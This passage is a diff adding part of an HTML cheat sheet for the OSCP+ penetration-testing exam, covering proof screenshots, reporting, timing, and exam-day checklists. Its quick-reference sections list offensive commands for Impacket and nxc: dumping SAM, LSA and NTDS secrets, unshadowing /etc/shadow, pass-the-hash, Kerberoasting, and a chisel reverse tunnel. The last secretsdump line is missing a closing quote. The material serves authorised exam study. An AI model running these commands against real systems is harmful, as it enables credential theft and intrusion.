@@ -1,0 +1,910 @@
+<h2 id="ref-18-reporting-documentation">18. REPORTING &amp; DOCUMENTATION</h2>
+<blockquote>
+<p><strong>Official proof rule:</strong> each <code>local.txt</code> / <code>proof.txt</code> must be shown from its <strong>original location</strong> in an <strong>interactive shell</strong> using <code>cat</code> or <code>type</code>, and the same screenshot must show the target's IP address using <code>ip addr</code>, <code>ifconfig</code> or <code>ipconfig</code>. A web-based shell is not valid for proof-file submission.</p>
+</blockquote>
+<blockquote>
+<p><strong>Control-panel rule:</strong> submit every obtained <code>local.txt</code> / <code>proof.txt</code> value in the exam control panel <strong>before the attack window ends</strong>.</p>
+</blockquote>
+<details id="ref-18-1-screenshot-requirements-never-fail-on-this">
+<summary>📸 18.1 Screenshot Requirements --- Never Fail on This</summary>
+<p><code>[REPORT:PROOF] [EVIDENCE:PACKET]</code></p>
+<pre class="ref-code"><code class="language-bash"># ── LINUX PROOF SCREENSHOT ──
+# Single command that captures the required pair plus useful context:
+hostname; id; ip -4 addr show scope global | grep 'inet '; pwd; ls -l &lt;exact path from control panel / where you found it&gt;; cat &lt;exact path from control panel / where you found it&gt;
+# OR (more readable):
+echo "=== HOSTNAME ===" &amp;&amp; hostname
+echo "=== USER ===" &amp;&amp; id &amp;&amp; whoami
+echo "=== IP ===" &amp;&amp; ip -4 addr show scope global | grep 'inet '
+echo "=== PROOF ===" &amp;&amp; ls -l &lt;exact path from control panel / where you found it&gt;; cat &lt;exact path from control panel / where you found it&gt;
+
+# ── WINDOWS PROOF SCREENSHOT ──
+echo === HOSTNAME === &amp;&amp; hostname
+echo === USER === &amp;&amp; whoami
+echo === IP === &amp;&amp; ipconfig | findstr /I "IPv4"
+echo === PROOF === &amp;&amp; dir &lt;exact path from control panel / where you found it&gt; &amp;&amp; type &lt;exact path from control panel / where you found it&gt;
+
+# ── WHAT THE SCREENSHOT MUST SHOW ──
+# REQUIRED: full proof.txt/local.txt contents read with cat/type from the ORIGINAL path
+# (confirm that path with ls/dir first; use the exact path from the control panel / where you found it)
+# REQUIRED: target IP via ip addr/ifconfig/ipconfig in the SAME readable screenshot
+# REQUIRED: run in an interactive target shell (PowerShell Core/PSSession should count — confirm against the current Exam Guide before relying on it)
+# Optional context: hostname + whoami/id + current directory
+# FILENAME (Bank, verbatim): TARGET_local_YYYYMMDD-HHMMZ.png — TARGET is the target host/IP, local/proof is the flag kind, stamp is UTC with a Z suffix. One file per flag: a second shot of the same flag gets a NEW timestamp, never overwrites the first.
+
+# ── TAKE SCREENSHOTS AS YOU GO ──
+# Don't wait until the end — screenshot every major step:
+# - Initial nmap results
+# - Service version that led to exploit
+# - Exploit running
+# - Initial shell (whoami)
+# - Privesc technique used
+# - Root/Admin proof
+</code></pre>
+</details>
+<details id="ref-18-2-proof-file-locations">
+<summary>📄 18.2 Proof File Locations</summary>
+<p><code>[REPORT:PROOF]</code></p>
+<pre class="ref-code"><code># Confirm the path FIRST: ls -l /root/proof.txt /home/*/proof.txt 2>/dev/null; dir C:\Users\*\Desktop\proof.txt — then use the exact path from where you found it (a non-root / non-Administrator shell lands elsewhere).
+LINUX:
+  User flag: /home/USERNAME/local.txt
+  Root flag: /root/proof.txt
+
+WINDOWS:
+  User flag: C:\Users\USERNAME\Desktop\local.txt
+  Admin flag: C:\Users\Administrator\Desktop\proof.txt
+
+IMPORTANT:
+  - Confirm the path FIRST with ls / dir before catting/typing it — the paths below are the usual
+    locations, not a promise. Use the exact path from the Exam Control Panel / where you found it;
+    on AD machines the objective path comes from the control panel, not from these defaults.
+  - Use the exact ORIGINAL flag path present on the target; do not copy/download it for proof
+  - Submit flags in the control panel AS SOON AS you get them
+  - Don't rely on memory — copy/paste to notes immediately
+  - If access is denied, verify the exact path, identity and ACL; do not infer success/failure from one guess
+  - On stand-alone machines, both flags contribute points — don't skip local.txt
+  - On AD machines, do NOT infer points from local.txt/proof.txt; follow the exact objectives and values shown in the Exam Control Panel
+  
+STAND-ALONE MACHINE POINTS:
+  - Initial access / local.txt objective = 10 pts
+  - Privilege escalation / proof.txt objective = +10 pts
+  - Fully completed stand-alone machine = 20 pts
+  - AD set scoring is separate: machine #1 = 10, machine #2 = 10, machine #3 = 20 (40 total)
+  - Document every attack step, command and relevant output; insufficient documentation can reduce or eliminate credit
+</code></pre>
+</details>
+<details id="ref-18-3-note-taking-template-use-per-machine">
+<summary>📝 18.3 Fast Live Notes Per Target</summary>
+<p><code>[EVIDENCE:PACKET] [OUTPUT:TRIAGE]</code></p>
+<pre class="ref-code"><code class="language-text">TARGET: IP / hostname / role
+STATUS: scanning | foothold | local | root/SYSTEM | documented
+
+OPEN SERVICES: port/proto → service/version → decisive note
+CREDENTIAL/MATERIAL: principal → type → source → proven scope
+ATTACK PATH: observation → hypothesis → decisive command → result
+FOOTHOLD: vector → exact command/request → resulting user/session
+PRIVESC: prerequisite → validation → trigger → resulting identity
+EVIDENCE: flags submitted / screenshots / exploit URL / modified code
+LAST PROGRESS: <time> / NEXT ROTATION CHECK: <time>
+</code></pre>
+<h3>Five-line live-note rule</h3>
+<pre class="ref-code"><code class="language-text">OBSERVED:
+COMMAND / REQUEST:
+SIGNAL / ERROR:
+WHAT IT PROVES:
+NEXT DECISIVE TEST:
+</code></pre>
+<p>Write commands, provenance, decisive output and reasoning while attacking. Save polished prose for the report phase.</p>
+</details>
+
+<details id="ref-18-4-oscp-report-structure">
+<summary>📊 18.4 Report Structure — Reproducible, Ordered, Unambiguous</summary>
+<p><code>[REPORT:PROOF] [EVIDENCE:PACKET]</code></p>
+<ol>
+<li>High-level summary.</li>
+<li>Concise methodology and relevant tools.</li>
+<li>One section per target in control-panel order: identity → enumeration → initial access → post-exploitation → privilege escalation → official proof.</li>
+<li>Appendix only where useful: modified exploit code, selected outputs, supporting material.</li>
+</ol>
+<p>Unmodified public exploit: preserve/provide source URL. Modified exploit: preserve changed code, original URL, relevant shellcode command and explain the changes.</p>
+<pre class="ref-code"><code class="language-text">PRE-UPLOAD
+[ ] target sections, IPs and report order checked against the control panel
+[ ] compromise reproducible from report alone
+[ ] official proof screenshots readable
+[ ] proof screenshots named TARGET_local_YYYYMMDD-HHMMZ.png (unique per flag — never overwrite)
+[ ] PDF reopened and checked
+[ ] exact required PDF filename
+[ ] unencrypted .7z created on Kali
+[ ] archive within current size limit
+[ ] upload MD5 compared
+[ ] final Submit File clicked
+</code></pre>
+</details>
+
+<details id="ref-18-5-time-management-2026-rotation-strategy">
+<summary>⏱️ 18.5 Time Management — Evidence-Driven Rotation</summary>
+<p><code>[TIME:ROTATE]</code></p>
+<p>No universal "AD first" or "standalone first" strategy: work the strongest evidence.</p>
+<h3>Opening ~45 minutes</h3>
+<ul>
+<li>Read control-panel objectives/points.</li>
+<li>Run one clean full-TCP <strong>discovery</strong> per target; fingerprint confirmed opens after the map stabilizes.</li>
+<li>Record hostnames/vhosts and start issued-credential AD checks.</li>
+<li>Choose the strongest signals, not favorite machines.</li>
+</ul>
+<h3>Stay while evidence improves</h3>
+<pre class="ref-code"><code class="language-text">new credential / file / share / source / config
+new reachable host/service
+new privilege / writable privileged object
+new AD edge / working primitive / validated exploit condition
+</code></pre>
+<p>No new evidence → record failed hypothesis + return condition → rotate. A clock is a safety rail, not a reason to abandon obvious progress.</p>
+<h3>Bank points immediately</h3>
+<ol><li>Official screenshot.</li><li>Control-panel submission.</li><li>Exact exploit/privesc steps + source URLs.</li><li>Update point/evidence board.</li></ol>
+<h3>When proof is banked — protect it before chasing more</h3>
+<p>Scaled scoring from 1 Dec 2026 (400/500 passes): raw totals are planning only. Attempt every machine and submit even if raw looks low — a raw total is not a pass guarantee.</p>
+<pre class="ref-code"><code class="language-text">[ ] every earned flag submitted
+[ ] every AD step objective value submitted in the control panel (not just flags)
+[ ] proof screenshots valid
+[ ] IP + full flag visible
+[ ] proof read from original location via interactive shell
+[ ] exploit/privesc steps reproducible
+[ ] modified exploit changes preserved
+[ ] every counted screenshot reopened/readable while access exists
+</code></pre>
+<p>Bank proof before breaks. Eat, hydrate and rest; repeated commands/skipped output are fatigue signals.</p>
+<h3>Read output twice</h3>
+<pre class="ref-code"><code class="language-text">1. Read summary + exact error/status.
+2. Search ERROR / FAIL / WARN / password / user / writable / service / path.
+3. Compare with hypothesis.
+4. Classify failing layer before changing tools.
+</code></pre>
+</details>
+
+<hr/>
+<h2 id="ref-19-quick-reference">19. QUICK REFERENCE</h2>
+<blockquote><p>Recall aid only. Cockpit + Service Router remain the primary exam navigation.</p></blockquote>
+<details id="ref-19-1-ports-services-reference">
+<summary>🔌 19.1 Ports &amp; Services — Recognition Reference</summary>
+<pre class="ref-code"><code class="language-text">21 FTP          22 SSH          25 SMTP          53 DNS
+80/443 HTTP/S   88 Kerberos     111 RPCbind      135 MSRPC
+139/445 SMB     161 UDP SNMP    389/636 LDAP     1433 MSSQL
+1521 Oracle     2049 NFS        2375 Docker API  3268/3269 GC
+3306 MySQL      3389 RDP        5432 PostgreSQL  5985/5986 WinRM
+6379 Redis      8080/8443 Web   9200 Elasticsearch
+11211 Memcached 27017 MongoDB
+</code></pre>
+</details>
+<details id="ref-19-2-impacket-complete-toolkit">
+<summary>🛠️ 19.2 Impacket — Exam-Time Command Families</summary>
+<p>Installed <code>-h</code> wins if syntax differs. Authentication does not imply authorization/admin execution.</p>
+<pre class="ref-code"><code class="language-bash"># EXECUTION — after rights are proven
+impacket-psexec  "$DOMAIN/$AUTH_USER@$TARGET"
+impacket-smbexec "$DOMAIN/$AUTH_USER@$TARGET"
+impacket-wmiexec "$DOMAIN/$AUTH_USER@$TARGET"
+impacket-atexec  "$DOMAIN/$AUTH_USER@$TARGET" 'whoami'
+
+# KERBEROS
+impacket-GetNPUsers "$DOMAIN/" -dc-ip "$DC_IP" -usersfile users.txt -request -no-pass
+impacket-GetUserSPNs "$DOMAIN/$AUTH_USER" -dc-ip "$DC_IP" -request
+impacket-getTGT "$DOMAIN/$AUTH_USER" -dc-ip "$DC_IP"   # without -dc-ip, DNS must resolve the DC; -k uses the ccache it writes
+impacket-getST "$DOMAIN/$AUTH_USER" -spn "cifs/$TARGET" -dc-ip "$DC_IP"
+
+# CREDENTIAL EXTRACTION — read [AD:SECRETS] first
+impacket-secretsdump "$DOMAIN/$AUTH_USER@$TARGET"
+impacket-secretsdump -just-dc-user Administrator -dc-ip "$DC_IP" "$DOMAIN/$AUTH_USER@$DC"
+
+# ENUM / CLIENTS
+impacket-lookupsid "$DOMAIN/$AUTH_USER@$TARGET"
+impacket-rpcdump "$TARGET"
+impacket-smbclient "$DOMAIN/$AUTH_USER@$TARGET"
+impacket-mssqlclient "$DOMAIN/$AUTH_USER@$TARGET"
+
+# PASS-THE-HASH
+impacket-wmiexec -hashes ":$NTLM" "$DOMAIN/$AUTH_USER@$TARGET"
+
+# KERBEROS CACHE
+export KRB5CCNAME=/absolute/path/user.ccache
+impacket-wmiexec -k -no-pass "$DOMAIN/$AUTH_USER@$TARGET"
+</code></pre>
+</details>
+<details id="ref-19-3-nxc-full-reference">
+<summary>⚡ 19.3 nxc Full Reference</summary>
+<pre class="ref-code"><code class="language-bash"># ── SMB ──
+nxc smb $IP -u "$AUTH_USER" -p "$AUTH_PASS"
+nxc smb IP -u user -H NTLMHASH          # PtH
+# Lockout-aware validation: one known/evidence-derived combination first
+nxc smb "$TARGET" -u "$AUTH_USER" -p "$AUTH_PASS"
+# If policy is known and evidence justifies a shortlist, use the Credential Debt/Guard workflow instead of blind spraying.
+nxc smb $IP -u "$AUTH_USER" -p "$AUTH_PASS" --shares      # List shares
+nxc smb $IP -u "$AUTH_USER" -p "$AUTH_PASS" --sessions    # Active sessions
+nxc smb $IP -u "$AUTH_USER" -p "$AUTH_PASS" --users       # Domain users
+nxc smb $IP -u "$AUTH_USER" -p "$AUTH_PASS" --groups      # Domain groups
+nxc smb $IP -u "$AUTH_USER" -p "$AUTH_PASS" --computers   # Domain computers
+nxc smb $IP -u "$AUTH_USER" -p "$AUTH_PASS" --loggedon-users
+nxc smb $IP -u "$AUTH_USER" -p "$AUTH_PASS" --sam         # Dump SAM — local admin only
+nxc smb $IP -u "$AUTH_USER" -p "$AUTH_PASS" --lsa         # Dump LSA — local admin only
+nxc smb $IP -u "$AUTH_USER" -p "$AUTH_PASS" --ntds        # Dump NTDS — DC + DCSync rights only (see AD §9.0A.1 gate)
+nxc smb $IP -u "$AUTH_USER" -p "$AUTH_PASS" -x 'whoami'   # Run cmd command
+nxc smb $IP -u "$AUTH_USER" -p "$AUTH_PASS" -X 'Get-Process'  # Run PS command
+nxc smb $IP -u "$AUTH_USER" -p "$AUTH_PASS" --local-auth  # Local account auth
+# Validate a recovered local-admin hash on one justified host first; expand only through observed in-scope SMB targets / Credential Debt.
+nxc smb "$TARGET" -u "$AUTH_USER" -H "$NTLM_HASH" --local-auth
+
+# ── WINRM ──
+nxc winrm $IP -u "$AUTH_USER" -p "$AUTH_PASS"
+nxc winrm $IP -u "$AUTH_USER" -p "$AUTH_PASS" -x 'whoami'
+
+# ── SSH ──
+nxc ssh $IP -u "$AUTH_USER" -p "$AUTH_PASS"
+# Use only an evidence-derived shortlist against one justified host
+[ -s "$SHORTLIST" ] && nxc ssh "$TARGET" -u root -p "$SHORTLIST"
+
+# ── MSSQL ──
+nxc mssql $IP -u "$AUTH_USER" -p "$AUTH_PASS" -q "SELECT @@version"
+nxc mssql $IP -u "$AUTH_USER" -p "$AUTH_PASS" --local-auth
+nxc mssql $IP -u "$AUTH_USER" -p "$AUTH_PASS" -x "whoami"  # xp_cmdshell
+
+# ── RDP ──
+nxc rdp $IP -u "$AUTH_USER" -p "$AUTH_PASS"
+# Validate one justified host first; do not broad-spray RDP
+nxc rdp "$TARGET" -u "$AUTH_USER" -p "$AUTH_PASS"   # evidence-derived account, not Administrator (highest lockout risk — see 03 §8.1)
+
+# ── OUTPUT INTERPRETATION ──
+# [+] GREEN  = Authentication success
+# [-] RED    = Authentication failure
+# [*] BLUE   = Information
+# Pwn3d!    = Local admin / can execute commands
+</code></pre>
+</details>
+<details id="ref-19-4-essential-resources">
+<summary>🔗 19.4 Essential Resources</summary>
+<p><strong>Online resources are permitted per the FAQ (see 12 §22); AI/LLM chatbots are not — do not open <em>those</em> during the exam/reporting window.</strong> Single source of truth for links, with last-checked dates: <button type="button" onclick="openRef('ref-22-online-resources')">12-online-resources.html →</button>. This list is the short exam-day copy (16 of its links are not in that file, so it is kept, not deleted).</p>
+<pre class="ref-code"><code>PRIVILEGE ESCALATION:
+  GTFOBins (Linux):     <a data-pre-exam-only href="https://gtfobins.github.io" target="_blank" rel="noopener noreferrer">https://gtfobins.github.io ↗</a>
+  LOLBAS (Windows):     <a data-pre-exam-only href="https://lolbas-project.github.io" target="_blank" rel="noopener noreferrer">https://lolbas-project.github.io ↗</a>
+  WADComs (AD):         <a data-pre-exam-only href="https://wadcoms.github.io" target="_blank" rel="noopener noreferrer">https://wadcoms.github.io ↗</a>
+
+SHELLS &amp; PAYLOADS:
+  RevShells generator:  <a data-pre-exam-only href="https://www.revshells.com" target="_blank" rel="noopener noreferrer">https://www.revshells.com ↗</a>
+  PayloadsAllTheThings: <a data-pre-exam-only href="https://github.com/swisskyrepo/PayloadsAllTheThings" target="_blank" rel="noopener noreferrer">https://github.com/swisskyrepo/PayloadsAllTheThings ↗</a>
+
+EXPLOIT DATABASES:
+  ExploitDB:            <a data-pre-exam-only href="https://www.exploit-db.com" target="_blank" rel="noopener noreferrer">https://www.exploit-db.com ↗</a>
+  Packetstorm:          <a data-pre-exam-only href="https://packetstormsecurity.com" target="_blank" rel="noopener noreferrer">https://packetstormsecurity.com ↗</a>
+  NVD CVE:              <a data-pre-exam-only href="https://nvd.nist.gov/vuln/search" target="_blank" rel="noopener noreferrer">https://nvd.nist.gov/vuln/search ↗</a>
+
+HASH CRACKING:
+  Hashcat examples:     <a data-pre-exam-only href="https://hashcat.net/wiki/doku.php?id=example_hashes" target="_blank" rel="noopener noreferrer">https://hashcat.net/wiki/doku.php?id=example_hashes ↗</a>
+  CrackStation:         <a data-pre-exam-only href="https://crackstation.net" target="_blank" rel="noopener noreferrer">https://crackstation.net ↗</a>  (quick online check)
+  Hashes.com:           <a data-pre-exam-only href="https://hashes.com/en/decrypt/hash" target="_blank" rel="noopener noreferrer">https://hashes.com/en/decrypt/hash ↗</a>
+
+ENCODING/DECODING:
+  CyberChef:            <a data-pre-exam-only href="https://gchq.github.io/CyberChef" target="_blank" rel="noopener noreferrer">https://gchq.github.io/CyberChef ↗</a>
+  JWT decoder:          <a data-pre-exam-only href="https://jwt.io" target="_blank" rel="noopener noreferrer">https://jwt.io ↗</a>
+
+OSCP REFERENCE:
+  HackTricks:           <a data-pre-exam-only href="https://book.hacktricks.xyz" target="_blank" rel="noopener noreferrer">https://book.hacktricks.xyz ↗</a>
+  IppSec YouTube:       <a data-pre-exam-only href="https://www.youtube.com/@ippsec" target="_blank" rel="noopener noreferrer">https://www.youtube.com/@ippsec ↗</a>
+  S1ren OSCP guide:     <a data-pre-exam-only href="https://github.com/0xsyr0/OSCP" target="_blank" rel="noopener noreferrer">https://github.com/0xsyr0/OSCP ↗</a>
+  TJ Null List:         <a data-pre-exam-only href="https://docs.google.com/spreadsheets/d/1dwSMIAPIam0PuRBkCiDI88pU3yzrqqHkDtBngUHNCw8" target="_blank" rel="noopener noreferrer">https://docs.google.com/spreadsheets/d/1dwSMIAPIam0PuRBkCiDI88pU3yzrqqHkDtBngUHNCw8 ↗</a>
+
+AD REFERENCE:
+  AD Security:          <a data-pre-exam-only href="https://adsecurity.org" target="_blank" rel="noopener noreferrer">https://adsecurity.org ↗</a>
+  HackTricks AD:        <a data-pre-exam-only href="https://book.hacktricks.xyz/windows-hardening/active-directory-methodology" target="_blank" rel="noopener noreferrer">https://book.hacktricks.xyz/windows-hardening/active-directory-methodology ↗</a>
+  BloodHound queries:   <a data-pre-exam-only href="https://github.com/ly4k/BloodHound/" target="_blank" rel="noopener noreferrer">https://github.com/ly4k/BloodHound/ ↗</a>
+
+WORDLISTS:
+  SecLists:             <a data-pre-exam-only href="https://github.com/danielmiessler/SecLists" target="_blank" rel="noopener noreferrer">https://github.com/danielmiessler/SecLists ↗</a>
+  Assetnote:            <a data-pre-exam-only href="https://wordlists.assetnote.io" target="_blank" rel="noopener noreferrer">https://wordlists.assetnote.io ↗</a>
+
+OSCP EXAM GUIDE:
+  Official:             <a data-pre-exam-only href="https://help.offsec.com/hc/en-us/articles/360040165632-OSCP-Exam-Guide" target="_blank" rel="noopener noreferrer" title="OffSec guide — check live before submitting">Official OSCP+ Exam Guide ↗</a>
+</code></pre>
+</details>
+<details id="ref-19-5-one-liner-command-bank">
+<summary>⚡ 19.5 One-Liner Command Bank</summary>
+<pre class="ref-code"><code class="language-bash">#Git clone and push using ssh : 
+# Git: use your own host/repo — no lab host is an exam step (private-lab lines removed).
+
+#Finding A file
+find / -type f \( -name local.txt -o -name proof.txt \) 2&gt;/dev/null   # OSCP flags are local.txt/proof.txt, not user.txt (HTB naming)
+
+# mtu packet set
+sudo ifconfig tun0 mtu 1198
+
+# ── QUICK WINS ──
+# Check sudo instantly:
+sudo -l 2&gt;/dev/null
+
+# Find SUID instantly:
+find / -perm -4000 -type f 2&gt;/dev/null
+
+# Find world-writable:
+find / -writable -type f 2&gt;/dev/null | grep -v proc | grep -v sys
+
+# Find passwords in files:
+grep -r "password\|passwd\|secret\|credential" /var/www/ 2&gt;/dev/null
+grep -r "password" /etc/ 2&gt;/dev/null | grep -v "#" | grep -v "Binary"
+
+# Check cron:
+cat /etc/cron* /var/spool/cron/crontabs/* 2&gt;/dev/null | grep -v "^#"
+
+# Check capabilities:
+getcap -r / 2&gt;/dev/null
+
+# Check listening services (internal):
+ss -tulnp | grep "127.0.0.1"
+netstat -antup | grep "127.0.0.1"
+
+# Check for ssh keys:
+find / -type f \( -name "id_rsa" -o -name "id_ecdsa" -o -name "id_ed25519" \) 2&gt;/dev/null
+
+# Unshadow for cracking:
+unshadow /etc/passwd /etc/shadow &gt; /tmp/combined.txt
+
+# ── PORT FORWARDING ONE-LINERS ──
+# SSH local forward:
+ssh -L 8080:127.0.0.1:8080 -N user@PIVOT -i key
+
+# Chisel forward:
+./chisel client LHOST:8000 R:socks &amp;
+
+# Socat forward:
+socat TCP-LISTEN:8080,fork TCP:INTERNAL_IP:80 &amp;
+
+# ── SHELL UPGRADE ONE-LINER ──
+python3 -c 'import pty;pty.spawn("/bin/bash")' ; stty raw -echo ; fg
+
+# ── WINDOWS QUICK CHECKS ──
+# Check all privesc vectors in one shot:
+whoami /all
+net user
+systeminfo
+tasklist
+schtasks /query /fo csv
+reg query HKCU\SOFTWARE\Policies\Microsoft\Windows\Installer /v AlwaysInstallElevated 2&gt;nul
+reg query HKLM\SOFTWARE\Policies\Microsoft\Windows\Installer /v AlwaysInstallElevated 2&gt;nul   # one-shot triage, not a baseline — the baseline in 05 §1 already covers this
+
+# Quick cred hunt:
+findstr /si "password" *.txt *.xml *.ini *.config 2&gt;nul
+dir /s /b *pass* *cred* *vnc* 2&gt;nul
+
+# ── AD QUICK WINS ──
+# AS-REP roast with no creds:
+impacket-GetNPUsers DOMAIN/ -dc-ip IP -request -no-pass -usersfile users.txt
+
+# Kerberoast with creds:
+impacket-GetUserSPNs DOMAIN/user -dc-ip IP -request
+
+# One-password validation across a tiny confirmed-user shortlist:
+# Lockout-aware only: $USERS = evidence-derived shortlist; AUTH_PASS is session-only
+[ -s "$USERS" ] && nxc smb "$TARGET" -u "$USERS" -p "$AUTH_PASS" --continue-on-success
+
+# If DCSync is proven, collect only the required account first:
+impacket-secretsdump -just-dc-user "$DCSYNC_USER" -dc-ip "$DC_IP" -outputfile "dcsync-$DCSYNC_USER" "$DOMAIN/$AUTH_USER@$DC
+</code></pre>
+</details>
+<hr/>
+<details id="ref-19-x-stuck-20-30-minutes-reset-procedure">
+<summary>★ 19.x STUCK \&gt; 20--30 MINUTES --- RESET PROCEDURE</summary>
+<p><code>[STUCK:RESET]</code></p>
+<pre class="ref-code"><code class="language-text">STOP EXPLOITING
+      ↓
+FULL TCP PORTS?
+      ↓
+UDP?
+      ↓
+HOSTNAME / VHOST?
+      ↓
+MANUAL SERVICE ENUM?
+      ↓
+EXACT VERSION / BUILD?
+      ↓
+SOURCE / CONFIG / BACKUP?
+      ↓
+CREDENTIAL REUSE?
+      ↓
+INTERNAL-ONLY SERVICE?
+      ↓
+AUTOMATED PRIVESC?
+      ↓
+ACL / SUID / SERVICE / TASK?
+      ↓
+CVE PREREQUISITES?
+      ↓
+NEW HYPOTHESIS
+</code></pre>
+<p>If you have been repeating the same exploit path for 30 minutes, stop
+and enumerate a different layer.</p>
+</details>
+<h2 id="ref-20-exam-day-checklist">20. EXAM DAY CHECKLIST</h2>
+<details id="ref-20-1-before-the-exam-starts">
+<summary>🌅 20.1 Before the Exam Starts</summary>
+<pre class="ref-code"><code>NIGHT BEFORE:
+[ ] Sleep 7-8 hours minimum — this is non-negotiable
+[ ] Prepare food and water
+[ ] Test VPN connection
+[ ] Verify Kali VM is running properly
+[ ] AD reference files open (BloodHound ACL + AD Commands) — if blank, you copied only index.html → fix: copy the whole src/content/30-active-directory/ tree next to index.html (or use the built single file that inlines them) and re-open
+[ ] Check all tools are installed and updated
+[ ] Review your notes / cheatsheet one final time
+[ ] Set up tmux config
+[ ] Prepare note-taking template (copy for 6 machines: 3 AD + 3 standalone)
+[ ] Know exam end time and set alarms for breaks
+
+30 MINUTES BEFORE:
+[ ] Verify normal Internet + backup hotspot/power plan
+[ ] Do NOT expect the exam VPN pack yet — OffSec sends it at the exact exam start
+[ ] Open note-taking application
+[ ] Open Burp Suite
+[ ] Start tmux session
+[ ] Verify tun0 IP: ip a show tun0
+[ ] Check: export LHOST=$(ip -4 addr show tun0 | grep -oP '(?&lt;=inet\s)\d+(\.\d+){3}')
+[ ] Have proof.txt screenshot template ready
+[ ] Have report template open
+[ ] Close/disable AI chatbot workflows — AI/LLMs are prohibited during exam AND reporting
+[ ] Read the exam instructions ONE MORE TIME
+[ ] Keep the current OffSec Exam Guide/FAQ bookmarked
+</code></pre>
+</details>
+<details id="ref-20-2-first-30-minutes-the-blitz">
+<summary>🚀 20.2 First 30 Minutes --- The Blitz</summary>
+<pre class="ref-code"><code class="language-bash"># ── AT THE EXACT START ──
+# Download/extract the OffSec exam-connection pack and connect with the provided OpenVPN config.
+# Read the control panel before touching a target.
+
+# ── LAUNCH INITIAL ENUMERATION ──
+# Create scope-ips.txt FIRST — one in-scope IP per line, from the control panel (e.g. printf '%s\n' 10.10.10.5 10.10.10.6 &gt; scope-ips.txt).
+test -s scope-ips.txt || echo "STOP: scope-ips.txt missing/empty — create it from the control panel before running the loops below"
+# Parallel ACROSS hosts is fine; do not stack noisy scanners against one host before discovery is trustworthy.
+while IFS= read -r IP; do
+  mkdir -p "$HOME/oscp/$IP"/{scans,loot,exploit,evidence}
+  sudo nmap -Pn -n -p- --open -T4 --max-retries 2 "$IP" -oA "$HOME/oscp/$IP/scans/tcp-all" &amp;
+done &lt; scope-ips.txt
+wait
+
+# Fingerprint confirmed opens only.
+while IFS= read -r IP; do
+  ports=$(awk -F/ '/^[0-9]+\/tcp[[:space:]]+open/{print $1}' "$HOME/oscp/$IP/scans/tcp-all.nmap" | paste -sd, -)
+  echo "[$IP] open TCP: $ports"
+  test -n "$ports" &amp;&amp; sudo nmap -Pn -n -sC -sV -p "$ports" "$IP" -oA "$HOME/oscp/$IP/scans/tcp-detail" &amp;
+done &lt; scope-ips.txt
+wait
+
+# Suspiciously sparse host? Stop noisy work against THAT host and rerun discovery calmer.
+
+# AutoRecon is optional for one unresolved target after manual review; do not let it replace reading output.
+# autorecon "$IP" --single-target --output "$HOME/oscp/$IP/autorecon"
+
+# ── WHILE SCANS RUN ──
+# Read the exam control panel carefully:
+# - Confirm the AD set username + password you've been issued
+# - Note any special instructions
+# - Note scoring breakdown
+# - Screenshot the control panel → control-panel-YYYYMMDD-HHMMZ.png (one file, never overwrite)
+
+# ── FIRST ACTIONS BASED ON OPEN PORTS ──
+# AD creds already issued → start AD enum with them immediately
+# SMB open everywhere → run nxc fingerprint
+# Port 88 open → it's an AD machine → note DC IP
+# Port 80 open → browse immediately, run gobuster
+</code></pre>
+</details>
+<details id="ref-20-3-machine-priority-decision-tree">
+<summary>🎯 20.3 Machine Priority &amp; Decision Tree — by evidence, not raw points (raw-point priority only — scaled scoring: attempt every machine, submit even if raw looks low)</summary>
+<pre class="ref-code"><code>Point units: src/data/point-units.json — AD set 40 = local 10 + proof 10 + DC 20; standalone 10 + 10. Raw totals are planning only (scaled scoring from 1 Dec 2026: 400/500 passes).
+
+STEP 1: IDENTIFY MACHINE TYPES
+  Port 88 (Kerberos) + Port 389 (LDAP) = DOMAIN CONTROLLER
+  Multiple Windows machines with 445, entered via issued creds = AD Set
+  Everything else = Standalone (own foothold needed for each)
+  A BOF may exist as ONE standalone's low-priv vector — it's no
+  longer a guaranteed separate box (see Section 17 note)
+
+STEP 2: ATTACK ORDER — CHOOSE BY SIGNAL
+  Run issued-credential AD enumeration immediately, but do not blindly spend hours there.
+  Compare AD findings with standalone findings.
+
+  Start with whichever gives the clearest evidence:
+    • valid credential → remote access / interesting share / BloodHound edge
+    • obvious vulnerable application/version with matching prerequisites
+    • exposed secret / writable path / file-read / command primitive
+
+  Work in 20–30 minute evidence blocks.
+  No new evidence → rotate.
+  New evidence → continue.
+
+  Re-evaluate after every flag: what is banked, what is still open, what is the next strongest signal.
+
+STEP 3: PLAN FROM SCALED SCORING, NOT RAW POINTS — from 1 Dec 2026: scaled scoring, 400/500 passes; a raw total is not a pass guarantee. Attempt every machine; bank every flag and AD step value; submit even if raw looks low. (The old 70-raw-point combinations are pre-Dec history — do not plan from them.)
+
+STEP 4: IF YOU GET STUCK
+  20–30 min or two failed tests with no new evidence = park the path
+  Record the failed hypothesis, missing prerequisite and exact return condition
+  Rotate to the strongest remaining signal; return only when evidence changes
+</code></pre>
+</details>
+<details id="ref-20-4-common-exam-mistakes-avoid-all-of-these">
+<summary>🚨 20.4 Common Exam Mistakes --- Avoid All of These</summary>
+<pre class="ref-code"><code>TECHNICAL MISTAKES:
+  ✗ Running several noisy enumerators against one host before its port map is trustworthy
+  ✗ Switching tools before classifying the exact error/output
+  ✗ Treating a failed pivot as a tunnel-tool problem before proving each route layer
+  ✗ Forgetting to check UDP ports (161 SNMP especially)
+  ✗ Not trying anonymous/null session on SMB and FTP
+  ✗ Not checking an evidence-based vendor/application default where lockout risk permits
+  ✗ Running Metasploit Auxiliary/Exploit/Post or Meterpreter on more than 1 target (rule: one selected target, chosen before any module use; even `check` locks it — see 02 §5.2)
+  ✗ Using a Metasploit module `check` on multiple targets (even one `check` locks the target — see 02 §5.2)
+  ✗ Using Metasploit for pivoting
+  ✗ Using SQLmap/SQLninja on the OSCP+ exam
+  ✗ Using Responder LLMNR/NBT-NS poisoning/spoofing
+  ✗ Using AI/LLM chatbots during the exam or report phase
+  ✗ Not URL-encoding payloads when injecting via URL
+  ✗ Not setting binary mode in FTP before downloading
+  ✗ Not testing found credentials on appropriate exposed in-scope services
+  ✗ Stopping at user shell — always try for root
+  ✗ Not reading /proc/self/fd/ when LFI is available
+  ✗ Missing internal ports (127.0.0.1 only services)
+  ✗ Not checking version numbers against searchsploit
+  ✗ Using staged payloads when target can't reach back
+
+DOCUMENTATION MISTAKES:
+  ✗ Not taking screenshot WITH IP visible
+  ✗ Proof screenshot shows filename but not contents
+  ✗ Forgetting to submit flags in control panel
+  ✗ Not documenting the exact exploit used
+  ✗ Missing screenshots of privilege escalation steps
+  ✗ Not noting every command that led to compromise
+  ✗ On a stand-alone, forgetting local.txt can leave 10 points unclaimed
